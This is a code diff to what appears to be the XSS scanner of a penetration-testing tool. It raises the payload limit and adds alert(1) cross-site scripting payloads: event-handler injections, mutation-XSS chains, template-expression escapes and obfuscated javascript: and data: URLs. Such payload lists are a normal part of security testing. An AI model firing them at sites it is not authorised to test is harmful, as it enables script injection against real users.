@@ -24,7 +24,7 @@ Config (--xss-context xss.json):
   "allow_payload": true,
   "allow_state_change": false,
   "browser": true,
-  "max_payloads": 6,
+  "max_payloads": 10,
   "endpoints": [
     {"method": "GET", "path": "/search", "param": "q", "transport": "query"},
     {"method": "POST", "path": "/search", "param": "q", "transport": "form"}
@@ -141,6 +141,39 @@ PAYLOADS = {
         '"1=\'><svg onload=alert(1)>',
     ],
 }
+
+# Modern handlers, mutation-XSS chains, and framework expression probes.
+PAYLOADS["html_text"] += [
+    '<input autofocus onfocus=alert(1)>',
+    '<video><source onerror=alert(1)>',
+    '<audio><source onerror=alert(1)>',
+    '<svg><animate onbegin=alert(1) attributeName=x dur=1s>',
+    '<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>',
+    '<noscript><p title="</noscript><img src=x onerror=alert(1)>">',
+    '<iframe srcdoc="&lt;script&gt;alert(1)&lt;/script&gt;">',
+]
+PAYLOADS["attr_double"] += [
+    '" onpointerover="alert(1)',
+    '" onbeforetoggle="alert(1)',
+]
+PAYLOADS["attr_single"] += [
+    "' onpointerover='alert(1)",
+    "' onbeforetoggle='alert(1)",
+]
+PAYLOADS["js_template"] += [
+    "{{constructor.constructor('alert(1)')()}}",
+    "{{$eval.constructor('alert(1)')()}}",
+    "${constructor.constructor('alert(1)')()}",
+]
+PAYLOADS["url_attr"] += [
+    "java\tscript:alert(1)",
+    "java\nscript:alert(1)",
+    "&#x6a;avascript:alert(1)",
+    "data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==",
+]
+PAYLOADS["xml"] += [
+    '<svg xmlns="http://www.w3.org/2000/svg"><animate onbegin="alert(1)" attributeName="x" dur="1s"/></svg>',
+]
 
 
 def finding(severity, title, url, detail="", evidence="", request=None,
@@ -357,7 +390,7 @@ def run(targets: List[str], xss_context: str = None, auth_token: str = None,
         print("[REFUSE] xss_context: endpoints list is required", flush=True)
         return []
     browser = cfg.get("browser") is not False
-    limit = int(cfg.get("max_payloads", 6))
+    limit = int(cfg.get("max_payloads", 10))
 
     session = requests.Session()
     session.headers.update({"User-Agent": "Mozilla/5.0 (Pentest; RedTeam/1.0)"})
